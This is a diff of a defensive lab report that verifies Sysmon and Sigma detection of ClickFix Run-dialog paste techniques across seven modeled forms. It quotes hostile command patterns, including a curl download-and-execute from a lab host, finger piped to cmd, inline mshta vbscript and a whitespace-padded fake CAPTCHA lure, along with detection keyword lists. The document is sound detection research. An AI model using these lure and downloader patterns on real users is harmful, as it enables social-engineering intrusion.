@@ -15,34 +15,42 @@ No traffic attributable to the declared attack tools
 (svchost.exe to public DNS resolvers), recorded in the check-lab-scope.py
 manifest via EID3 attribution (no NSM in .21).
 
-The 269-event normalized export contains seven declared-tool EID 3 connections
-to port 8080 and the Form-E connection to port 79. Port-79 record 44738 has PID
-5148 and event time `15:08:35.955Z`, matching the finger process in record
-44481, though Sysmon emitted `<unknown process>` in the network event's Image
-field. The off-lab svchost attribution comes from the separate post-run safety
-manifest, not from this normalized export. No packet, Zeek, Suricata,
-HTTP-header, or network User-Agent evidence is claimed.
+The 300-event normalized export merges the original A-E run with the F-G
+follow-on run. It contains seven declared-tool EID 3 connections to port 8080
+and the Form-E connection to port 79. Port-79 record 44738 has PID 5148 and
+event time `15:08:35.955Z`, matching the finger process in record 44481, though
+Sysmon emitted `<unknown process>` in the network event's Image field. The
+off-lab svchost attribution comes from the separate post-run safety manifest,
+not from this normalized export. No packet, Zeek, Suricata, HTTP-header, or
+network User-Agent evidence is claimed.
 
-This iteration verifies five of eight Windows scenarios: 5/8 = 62.5%, meeting
-the 0.6 coverage floor. It verifies execution after a modeled ClickFix paste;
-it does not detect the lure page, social-engineering text, clipboard operation,
-or human interaction itself.
+Forms F and G used only local `Set-Content` marker actions and produced no EID
+3 network events. They add nothing off-lab. The committed `check-lab-scope.py`
+evidence from the A-E run stands unchanged and remains the authoritative
+safety record.
+
+Seven of ten grounded, lab-runnable Windows forms are now verified: 7/10 =
+0.70, above the 0.60 coverage floor. The verification establishes execution
+after a modeled ClickFix paste; it does not detect the lure page,
+social-engineering text, clipboard operation, or human interaction itself.
 
 ## Run method and provenance
 
-The declared run window was `2026-12-10T15:08:03Z` through
-`2026-12-10T15:08:43Z`. The Proxmox guest agent started
-`C:\lab\victim-run-iter3.ps1` through PowerShell as `NT AUTHORITY\SYSTEM`.
-For each form the script wrote a modeled command to
-`HKU\.DEFAULT\...\Explorer\RunMRU`, updated `MRUList`, and launched the
-corresponding executable.
+The original A-E run window was `2026-12-10T15:08:03Z` through
+`2026-12-10T15:08:43Z`. The merged F-G follow-on window was
+`2026-12-11T07:29:18Z` through `2026-12-11T07:29:31Z`. The Proxmox guest agent
+started `C:\lab\victim-run-iter3.ps1` for A-E and
+`C:\lab\victim-run-FG.ps1` for F-G through PowerShell as
+`NT AUTHORITY\SYSTEM`. For each form the relevant script wrote a modeled
+command to `HKU\.DEFAULT\...\Explorer\RunMRU`, updated `MRUList`, and launched
+the corresponding executable.
 
 Every top process is therefore parented by the guest-agent PowerShell trigger,
 not `explorer.exe`. The EID 13 values independently establish the modeled
 RunMRU artifact, but this noninteractive execution does not prove that a human
 pasted a command or pressed Enter.
 
-## Five forms verified in iteration 3
+## Seven verified flows
 
 | Form | RunMRU evidence | Process, file, and network evidence | ATT&CK mapping |
 | --- | --- | --- | --- |
@@ -51,6 +59,8 @@ pasted a command or pressed Enter.
 | **C — cmd curl downloader** | Record 44080: `cmd /c curl.exe ... -o %TEMP%\c.ps1 & powershell.exe ... -File %TEMP%\c.ps1\1` (Sysmon doubles `%` in Details) | Records 44082/44084/44087 show `cmd -> curl` and `cmd -> PowerShell`. EID 3 records 44408/44409 reached kali:8080. EID 11 records 44085/44264 show `c.ps1` and marker C; EID 4104 record 866 shows the benign script. | T1204.002; T1059.001; T1105 |
 | **D — inline mshta vbscript** | Record 44440: `mshta vbscript:Execute(...CreateTextFile...)\1` | Record 44442 is a single mshta process; EID 11 record 44453 attributes marker D to it. No child interpreter or network event was observed for its ProcessGuid. | T1204.002; T1218.005 |
 | **E — finger-protocol downloader** | Record 44471: `finger lab@192.168.4.50 \| cmd\1` | Records 44473/44481/44482/44489 show `cmd -> finger` plus the pipe's `cmd -> PowerShell` execution path. EID 3 record 44738 is the PID-correlated TCP connection to `192.168.4.50:79`; `evidence/kali-finger.log` records the request. EID 4104 record 882 and EID 11 record 44668 show the delivered benign marker action. | T1204.002; T1059.001; T1105 |
+| **F — whitespace / `#` lure padding** | Record 48010: `powershell ... Set-Content clickfix-marker-F ...` followed by about 120 spaces and `# verify you are human - do not close this window - captcha token 7f3a\1` | EID 1 record 48022 is the local PowerShell marker process and EID 11 record 48275 is `clickfix-marker-F.txt`. The padding hides the real command from the victim's visible Run-box area. No EID 3 network event occurred. | T1204.002; T1059.001; T1027.010 |
+| **G — bare interpreter / LOLBIN-only paste** | Record 53135: `powershell -NoProfile -Command "Set-Content ... clickfix-marker-G.txt ..."\1`; it contains a bare `powershell` token and none of the alert-tier constructs (`http`, IEX, `-enc`, mshta-vbscript, finger, and similar). | EID 1 record 53137 is the local PowerShell marker process and EID 11 record 53318 is `clickfix-marker-G.txt`. No EID 3 network event occurred. This value matches the broad HUNT tier and does not match the precise alert tier. | T1204.002; T1059.001 |
 
 The benign payload references are `evidence/payloads/verify.hta`,
 `evidence/payloads/server.py`, and `evidence/payloads/stage1-decoded.ps1`;
@@ -61,16 +71,18 @@ recomputed here.
 ## Rule coverage and precision
 
 - `registry_set_clickfix_runmru_download.yml` is the precise alert tier and
-  matches all five RunMRU values: A via `http://`, B via `IEX`/`http://`, C via
-  `curl`/`http://`, D via `mshta vbscript:`, and E via bare `finger`. The bare
-  `finger` token fixes the earlier trailing-space defect. The rule also covers
-  UNC `\\` and `DavWWWRoot` constructs, although that scenario remains open.
+  matches Forms A-F through its existing constructs: A via `http://`, B via
+  `IEX`/`http://`, C via `curl`/`http://`, D via `mshta vbscript:`, E via bare
+  `finger`, and the new padded Form F. No Sigma change was made for this
+  follow-on. The rule also covers UNC `\\` and `DavWWWRoot` constructs,
+  although that scenario remains open.
 - `registry_set_runmru_interpreter_or_lolbin.yml` is the broad hunt tier. It
   matches bare interpreter or LOLBIN values such as `powershell.exe\1`, `pwsh`,
   `cmd`, `wscript`, `cscript`, `rundll32`, `regsvr32`, `schtasks`, `msiexec`,
-  and `%comspec%`. It intentionally matches none of Forms A–E because each
-  verified value contains an alert-tier construct and is excluded from the
-  hunt tier.
+  and `%comspec%`. Record 53135 is the first lab execution of the value this
+  rule was built for: Form G matches through the bare `powershell` token and
+  does not match the alert tier because it contains no alert construct. Forms
+  A-F remain excluded from the hunt tier because they match the alert tier.
 - `proc_creation_mshta_spawns_shell.yml` matches only Form A, record 42914.
   Form D is a measured blind spot because its inline scriptlet stays inside
   mshta and spawns no child. SigmaHQ already ships equivalent mshta child
@@ -89,18 +101,28 @@ recomputed here.
 All five rules are experimental and keep `fp_likelihood`, `precision_notes`,
 `recommended_role`, and `level` together. The precise RunMRU rule is a low-FP,
 level-high alert, with the caveat that the clean corpus contains only about
-three human RunMRU values. The broad RunMRU rule is a high-FP, level-medium
-hunt; the three supporting rules are also level-medium hunts.
+three human RunMRU values. The broad RunMRU rule is a high-FP, level-low hunt;
+the three supporting rules are level-medium hunts.
 
 ## Upstream overlap and distinct contribution
 
 SigmaHQ's `registry_set_runmru_command_execution.yml` (`f9d091f6`) is a broad,
-level-low RunMRU hunt that catches all five verified forms. Its level-high
+level-low RunMRU hunt that catches all seven verified forms. Its level-high
 `registry_set_potential_clickfix_execution.yml` (`f5fe36cf`) requires RunMRU,
 a URL, and a lure or tool; `registry_set_runmru_susp_command_execution.yml`
 (`a7df0e9e`) requires RunMRU, PowerShell or pwsh, and a suspicious argument.
 The latter two structurally miss the no-URL Form D (inline mshta scriptlet) and
 Form E (finger piped to cmd).
+
+Form F is the first `#`-padding positive sample in this lab; neither the clean
+nor prior positive corpus contained one. It supplies the missing gradeable
+positive for upstream padding rules
+`registry_set_susp_runmru_space_character.yml` (`7a1b4c5e`),
+`proc_creation_win_susp_clickfix_filefix_whitespace_padding.yml` (`3ae9974a`),
+and `proc_creation_win_susp_clickfix_filefix_execution.yml` (`d487ed4a`, which
+hard-requires `#`). The disposition is **upstream, adopt-and-measure**. This
+repository does not yet ship a dedicated padding rule; that is a future
+enhancement, not part of this iteration.
 
 This verification's RunMRU contribution is a precision-measured ALERT tier for
 the no-URL RunMRU forms (inline mshta scriptlet, finger) that upstream's
@@ -116,23 +138,23 @@ an equivalent portable complement to existing SigmaHQ coverage.
 
 ## Open scenario gaps
 
-These three Windows scenarios are **OPEN** and lab-runnable. They are not
-LAB-CAPABILITY exclusions:
+These are the three remaining **OPEN** forms among the ten grounded,
+lab-runnable Windows scenarios. They are not LAB-CAPABILITY exclusions:
 
-- **Genuine interactive Run-dialog paste — OPEN, highest priority.** Not yet
-  verified. win10inv currently has no interactive desktop session, and this
-  run used the guest agent as SYSTEM. Consequently every top process is
+- **Genuine interactive Explorer-parented paste — OPEN, highest priority.**
+  Not yet verified. win10inv currently has no interactive console user, and
+  these runs used the guest agent as SYSTEM. Consequently every top process is
   guest-agent-parented and RunMRU lands in `HKU\.DEFAULT`, not
   `HKU\<SID>\...`. Verification requires an interactive console paste that
   yields `explorer.exe` parentage and a user-SID RunMRU value.
-- **WebDAV/UNC map from the Run dialog — OPEN.** No WebDAV service or UNC share
-  was stood up in this run; this was a skipped step, not a missing lab
+- **WebDAV/UNC mount from the Run dialog — OPEN.** No WebDAV service was stood
+  up in these runs; this was a skipped step, not a missing lab
   capability. The precise alert tier now includes UNC `\\` and `DavWWWRoot`,
   but that coverage has not been lab-verified.
-- **FileFix / Explorer address-bar paste — OPEN.** FileFix produces no RunMRU
+- **FileFix / address-bar paste — OPEN.** This GUI form produces no RunMRU
   artifact, so both RunMRU tiers are structurally blind. It needs the
   alternative `explorer.exe`-parent provenance signal. SigmaHQ ships FileFix
-  rules that the lab can later grade.
+  rules that the lab can now grade in part with Form F's padding positive.
 
 macOS ClickFix and Linux ClickFix remain **LAB-CAPABILITY** exclusions: there
 is no macOS host and no `linux_verify_baseline`. See
